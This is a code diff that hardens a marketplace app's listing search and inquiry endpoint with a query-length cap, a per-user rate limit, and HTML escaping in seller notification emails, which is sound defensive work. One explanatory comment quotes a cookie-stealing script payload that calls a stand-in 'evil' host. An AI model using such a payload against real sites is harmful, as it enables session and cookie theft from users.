@@ -184,7 +184,10 @@ def _list_listings(request):
     if cat:
         qs = qs.filter(category=cat)
 
-    q = (qp.get("q") or "").strip()
+    # Cap search-query length to defend against a multi-megabyte `q`
+    # that triggers a full table-scan trigram-less ILIKE on the
+    # description field — used to be unbounded.
+    q = (qp.get("q") or "").strip()[:200]
     if q:
         qs = qs.filter(Q(title__icontains=q) | Q(description__icontains=q))
 
@@ -385,6 +388,11 @@ def listing_inquire(request, listing_id):
         return Response({"detail": "Message too long (max 2000 chars)"}, status=status.HTTP_400_BAD_REQUEST)
     contact_hint = (d.get("contact_hint") or "").strip()[:160]
 
+    # Inquiry abuse / email-spam defense — 30 inquiries per user
+    # per day. Without this, a single signed-in attacker could spam
+    # every seller's notification inbox at thousands of emails/min.
+    rate_limit("inquire", str(viewer.id), max_hits=30, window_s=86400)
+
     with transaction.atomic():
         inq = M.ListingInquiry.objects.create(
             listing=listing,
@@ -403,16 +411,22 @@ def listing_inquire(request, listing_id):
     try:
         seller_email = (listing.seller.email or "").strip()
         if seller_email and "@" in seller_email:
+            # HTML-escape every user-controlled field. Was f-string
+            # interpolating buyer_name + message + listing.title +
+            # contact_hint directly into HTML — a buyer with a
+            # display_name of `<script>fetch('//evil/?'+cookie)</script>`
+            # could pop script in the seller's webmail preview.
+            from html import escape as _esc
             buyer_name = viewer.display_name or viewer.username or "A buyer"
             send_email(
                 to=seller_email,
                 subject=f"New inquiry on \"{listing.title}\" — Synfluencers",
                 html_body=(
-                    f"<p><strong>{buyer_name}</strong> just sent you an inquiry "
-                    f"about your service <em>{listing.title}</em>.</p>"
+                    f"<p><strong>{_esc(buyer_name)}</strong> just sent you an inquiry "
+                    f"about your service <em>{_esc(listing.title)}</em>.</p>"
                     f"<blockquote style='border-left:3px solid #ff0033;padding-left:12px;color:#444'>"
-                    f"{message}</blockquote>"
-                    + (f"<p>Preferred contact: <code>{contact_hint}</code></p>" if contact_hint else "")
+                    f"{_esc(message)}</blockquote>"
+                    + (f"<p>Preferred contact: <code>{_esc(contact_hint)}</code></p>" if contact_hint else "")
                     + "<p>Reply directly through Synfluencers or via the contact "
                     "method they shared.</p>"
                 ),
